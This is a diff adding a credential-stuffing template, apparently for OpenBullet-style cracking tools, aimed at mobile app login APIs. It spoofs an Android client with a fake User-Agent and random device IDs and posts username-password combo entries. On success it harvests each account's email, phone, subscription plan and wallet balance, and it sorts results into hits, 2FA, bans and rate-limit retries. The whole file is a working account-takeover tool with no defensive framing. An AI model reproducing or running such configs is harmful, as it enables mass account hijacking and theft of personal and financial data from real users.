@@ -1,0 +1,70 @@
+# ============================================
+# Mobile App API Login Template
+# ============================================
+# Target: Mobile application APIs
+# Type: App-style authentication with device info
+# ============================================
+
+# Generate device identifiers
+FUNCTION RandomString "?h?h?h?h?h?h?h?h-?h?h?h?h-4?h?h?h-?h?h?h?h-?h?h?h?h?h?h?h?h?h?h?h?h" -> VAR "DEVICE_ID"
+FUNCTION CurrentUnixTime -> VAR "TIMESTAMP"
+
+# Step 1: Submit login with app-specific headers
+REQUEST POST "https://api.TARGET.com/v1/auth/login"
+  HEADER "User-Agent: TargetApp/3.5.0 (Android 12; SDK 31)"
+  HEADER "Accept: application/json"
+  HEADER "Accept-Language: en-US"
+  HEADER "Content-Type: application/json"
+  HEADER "X-App-Version: 3.5.0"
+  HEADER "X-Platform: android"
+  HEADER "X-Device-ID: <DEVICE_ID>"
+  HEADER "X-Client-ID: mobile-app-client"
+  HEADER "X-Timestamp: <TIMESTAMP>"
+  CONTENT "{\"email\":\"<USER>\",\"password\":\"<PASS>\",\"device_id\":\"<DEVICE_ID>\",\"platform\":\"android\"}"
+
+# Step 2: Parse authentication response
+PARSE "<SOURCE>" Json "$.access_token" -> VAR "ACCESS_TOKEN"
+PARSE "<SOURCE>" Json "$.refresh_token" -> VAR "REFRESH_TOKEN"
+PARSE "<SOURCE>" Json "$.user.id" -> VAR "USER_ID"
+
+# Step 3: Fetch user profile with token
+IF "<ACCESS_TOKEN>" DoesNotContain ""
+  REQUEST GET "https://api.TARGET.com/v1/user/me"
+    HEADER "User-Agent: TargetApp/3.5.0 (Android 12; SDK 31)"
+    HEADER "Accept: application/json"
+    HEADER "Authorization: Bearer <ACCESS_TOKEN>"
+    HEADER "X-App-Version: 3.5.0"
+    HEADER "X-Device-ID: <DEVICE_ID>"
+  
+  # Capture user information
+  PARSE "<SOURCE>" Json "$.email" -> CAP "Email"
+  PARSE "<SOURCE>" Json "$.display_name" -> CAP "Name"
+  PARSE "<SOURCE>" Json "$.phone" -> CAP "Phone"
+  PARSE "<SOURCE>" Json "$.premium" -> CAP "Premium"
+  PARSE "<SOURCE>" Json "$.subscription.plan" -> CAP "Plan"
+  PARSE "<SOURCE>" Json "$.wallet.balance" -> CAP "Balance"
+ENDIF
+
+# Step 4: Determine result
+KEYCHECK
+  KEYCHAIN SUCCESS OR
+    KEY "<RESPONSECODE>" EqualTo "200"
+    KEY "<SOURCE>" Contains "access_token"
+  KEYCHAIN FAILURE OR
+    KEY "<SOURCE>" Contains "invalid_credentials"
+    KEY "<SOURCE>" Contains "authentication_failed"
+    KEY "<RESPONSECODE>" EqualTo "401"
+  KEYCHAIN CUSTOM "2FA" OR
+    KEY "<SOURCE>" Contains "otp_required"
+    KEY "<SOURCE>" Contains "sms_verification"
+  KEYCHAIN CUSTOM "Upgrade Required" OR
+    KEY "<SOURCE>" Contains "app_update_required"
+    KEY "<RESPONSECODE>" EqualTo "426"
+  KEYCHAIN BAN OR
+    KEY "<SOURCE>" Contains "device_banned"
+    KEY "<SOURCE>" Contains "account_suspended"
+    KEY "<RESPONSECODE>" EqualTo "403"
+  KEYCHAIN RETRY OR
+    KEY "<RESPONSECODE>" EqualTo "429"
+    KEY "<RESPONSECODE>" EqualTo "503"
+    KEY "<SOURCE>" Contains "rate_limited"
